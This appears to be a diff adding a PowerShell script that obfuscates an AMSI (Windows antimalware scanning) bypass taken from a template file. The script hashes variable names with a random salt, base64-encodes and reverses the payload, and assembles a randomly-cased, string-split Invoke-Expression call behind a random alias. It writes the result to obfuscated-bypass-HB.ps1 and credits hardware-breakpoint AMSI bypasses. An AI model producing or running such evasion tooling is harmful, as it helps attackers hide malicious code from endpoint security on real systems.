@@ -1,0 +1,89 @@
+# Define the path to bypass_obfuscation_template.txt
+$csFilePath = ".\bypass_obfuscation_template.txt"
+
+
+function get_hash($name, $salt){
+    $hasher = [System.Security.Cryptography.HashAlgorithm]::Create('SHA256')
+    $hash = $hasher.ComputeHash([System.Text.Encoding]::UTF8.GetBytes($name+ $salt))
+
+    $hashString = [System.BitConverter]::ToString($hash)
+    $hashString = $hashString.Replace('-', '')
+    return $hashString
+}
+
+Function Get-Randomtext
+{
+    param([int]$PasswordLength = 10)
+ 
+    $CharacterSet = @{
+            Lowercase   = (97..122) | Get-Random -Count 10 | % {[char]$_}
+            Uppercase   = (65..90)  | Get-Random -Count 10 | % {[char]$_}
+            Numeric     = (48..57)  | Get-Random -Count 10 | % {[char]$_}
+    }
+ 
+    #Frame Random Password from given character set
+    $StringSet = $CharacterSet.Uppercase + $CharacterSet.Lowercase + $CharacterSet.Numeric
+ 
+    -join(Get-Random -Count $PasswordLength -InputObject $StringSet)
+}
+
+# Perform replacements
+$lines = Get-Content $csFilePath
+$len = $lines.count
+
+
+$salt = Get-Randomtext -PasswordLength 15
+
+
+
+
+for($i=0;$i-lt$len;$i++){
+    $varname = "template_var_name_$i"
+    $hashed = get_hash $varname $salt
+    $pattern = "\btemplate_var_name_$i\b"
+    $hashed = "v"+$hashed
+    $lines = $lines -replace $pattern, $hashed;
+    sleep 0.5
+}
+
+$tempfilename = Get-Randomtext
+$tempfilepath = ".\"+ $tempfilename +".txt"
+
+$fileContent = $lines;
+$fileContent | Set-Content $tempfilepath;
+
+
+$content = Get-Content -raw $tempfilepath;
+$filename = ".\obfuscated-bypass-HB.ps1"
+
+
+$obfuscatedName0 = Get-Randomtext;
+sleep 0.5
+$obfuscatedName1 = Get-Randomtext;
+sleep 0.5
+$obfuscatedName2 = Get-Randomtext;
+sleep 0.5
+$obfuscatedName3 = Get-Randomtext;
+sleep 0.5
+$obfuscatedName4 = Get-Randomtext;
+sleep 0.5
+
+$enc = [system.Text.Encoding]::ASCII
+$base64 = [Convert]::ToBase64String($enc.GetBytes($content) )
+$base64 = $b64 = "`"$base64`""
+$base64rev = $b64.ToCharArray() ; [array]::Reverse($base64rev) ; $best64 = -join $base64rev 
+$content =  '$'+$obfuscatedName0+' = '+ "$best64 ;"
+$content = $content +'$'+$obfuscatedName1+' = $'+$obfuscatedName0+'.ToCharArray() ; [array]::Reverse($'+$obfuscatedName1+') ; $'+$obfuscatedName0+' -join $'+$obfuscatedName1+' 2>&1> $null ;'
+$RandomCode = '$'+$obfuscatedName2+' = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String("$'+$obfuscatedName1+'")) ;'
+$RandomCode = ($RandomCode -split "" | %{if(@(0..1) | Get-Random){$_.toUpper()}else{$_.toLower()}}) -join "" 
+$RandomIEX = (("iN"+"voK"+"e"+"-"+"eXP"+"re"+"sSi"+"oN" -split "(.{$(Get-Random(1..3))})" -ne "" | % { '"' + $_ + '"' + "+" }) -join "").toString().trimend("+")
+$RandomCode = '$'+$obfuscatedName3+' = ' + $RandomIEX + ' ; New-Alias -name '+$obfuscatedName4+' -Value $'+$obfuscatedName3+' -Force ;'  + $RandomCode +' '+$obfuscatedName4+' $'+$obfuscatedName2+' ;'
+$RandomCode = ($RandomCode -split "" | %{if(@(0..1) | Get-Random){$_.toUpper()}else{$_.toLower()}}) -join "" ; 
+$content = $content + $RandomCode
+
+Write-Host "Obfuscated Fire and Forget Amsi bypasses using" -ForegroundColor Red ;
+Write-Host "HardWare Breakpoints by Maximilian Barz (S.1.l.k.y)" -ForegroundColor Red ;
+Write-Host "[OK]" -ForegroundColor Green ;
+
+$content | out-file $filename;
+rm $tempfilepath;
